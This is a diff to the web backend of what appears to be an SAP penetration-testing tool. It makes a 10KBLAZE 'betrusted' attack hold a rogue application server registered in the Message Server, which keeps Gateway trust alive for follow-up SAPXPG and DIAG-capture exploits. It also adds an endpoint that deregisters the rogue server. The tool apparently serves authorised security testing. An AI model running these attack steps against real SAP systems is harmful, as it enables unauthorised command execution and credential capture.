@@ -4632,6 +4632,7 @@ READ_ONLY_SAFE = frozenset({
     "/api/node/<sid>/enum_webservices",     # pre-auth SICF URL enumeration (issue #322)
     "/api/node/<sid>/forget_suppression",   # local-only instance suppression clear
     "/api/node/<sid>/lock",                 # local safety-control toggle
+    "/api/node/<sid>/betrusted_stop",       # restorative: deregisters a held 10KBLAZE rogue AS (issue #20)
     "/api/node/<sid>/ms_logon_capture_start",  # DIAG logon capture listener — local/relay, reads target only
     "/api/node/<sid>/ms_logon_capture_stop",   # stops the local DIAG logon capture listener
     "/api/node/<sid>/probe_rsau_api",       # metadata-only FUNCTION_EXISTS probe
@@ -12992,9 +12993,35 @@ def create_app(api: SAPMAPApi) -> Bottle:
                 if stop_event.is_set():
                     pass   # exploit already logged cancellation
                 elif ok:
+                    # HOLD THE REGISTRATION OPEN (issue #20).  The Message
+                    # Server reaps a registered app server ~10 s after its
+                    # TCP connection drops (observed as NIECONN_BROKEN), and
+                    # the gateway only trusts our IP while that rogue AS is
+                    # listed.  Previously this route set stop_event in the
+                    # `finally` the instant trust was confirmed, so the SMMS
+                    # entry vanished within seconds and the GW-trust window it
+                    # had just opened was already closing — the operator saw
+                    # the fake app server appear and then disappear.
+                    # try_betrusted_chain leaves the betrusted thread holding
+                    # the MS connection open (the caller owns stop_event), so
+                    # we now BLOCK here until the operator stops it (Stop
+                    # Betrusted Registration, or the global STOP button).  The
+                    # rogue AS stays listed in SMMS and the GW trust stays
+                    # live so follow-up GW SAPXPG / DIAG-capture exploits can
+                    # run against it.
                     print(f"[+] {sid}: Gateway now TRUSTED from "
-                          f"{attacker_ip or 'auto-detected IP'} "
-                          f"— GW exploit is available")
+                          f"{attacker_ip or 'auto-detected IP'} — rogue app "
+                          f"server HELD OPEN in the MS server table (stays "
+                          f"visible in SMMS).  GW SAPXPG / DIAG-capture "
+                          f"exploits can run against the live trust now.")
+                    print(f"[*] {sid}: Holding betrusted registration — use "
+                          f"'Stop Betrusted Registration' (or the global STOP "
+                          f"button) to deregister the rogue AS when finished.")
+                    _task_update(key, f"Betrusted held — {sid} rogue AS "
+                                      f"registered (Stop to deregister)")
+                    stop_event.wait()
+                    print(f"[*] {sid}: Betrusted registration stopped — rogue "
+                          f"app server deregistered from the Message Server.")
                 else:
                     print(f"[-] {sid}: Gateway did not become trusted. "
                           f"Try 'Create User (10KBLAZE Full Chain)' for the automated chain.")
@@ -13004,6 +13031,45 @@ def create_app(api: SAPMAPApi) -> Bottle:
 
         _bg(key, "Betrusted Attack", _run)
         return json.dumps({"status": "started"})
+
+    @app.route("/api/node/<sid>/betrusted_stop", method="POST")
+    def node_betrusted_stop(sid):
+        """Stop a held betrusted registration (issue #20).
+
+        Signals this node's 10KBLAZE betrusted stop_event(s) so the
+        hold-alive thread drops the MS TCP connection and the Message
+        Server deregisters our rogue app server (the SMMS entry is reaped
+        ~10 s later as NIECONN_BROKEN).  Restorative — it only removes
+        attacker-created MS state, never touches the target otherwise — so
+        it stays available in ``--read-only`` (classified READ_ONLY_SAFE,
+        the same bucket as ms_logon_capture_stop).  Returns ``stopped=0``
+        (no-op) when nothing is currently held for this node."""
+        response.content_type = "application/json"
+        node = api.state.get_node(sid)
+        if not node:
+            response.status = 404
+            return json.dumps({"error": "node_not_found",
+                                "message": f"Node {sid} not found"})
+        with _betrusted_stops_lock:
+            items = list(_betrusted_stops.items())
+        stopped = 0
+        for k, ev in items:
+            # Match this node's standalone betrusted hold AND its full-chain
+            # hold (both register under "<sid>:betrusted[_chain]").
+            if k in (f"{sid}:betrusted", f"{sid}:betrusted_chain"):
+                try:
+                    ev.set()
+                    stopped += 1
+                except Exception:
+                    pass
+        if stopped:
+            print(f"[*] {sid}: Stop Betrusted Registration — signalled "
+                  f"{stopped} held betrusted run(s); the rogue AS will "
+                  f"deregister as the MS connection drops.")
+        else:
+            print(f"[*] {sid}: Stop Betrusted Registration — no held "
+                  f"betrusted registration found for this node.")
+        return json.dumps({"ok": True, "sid": sid, "stopped": stopped})
 
     @app.route("/api/node/<sid>/set_attacker_ip", method="POST")
     def node_set_attacker_ip(sid):
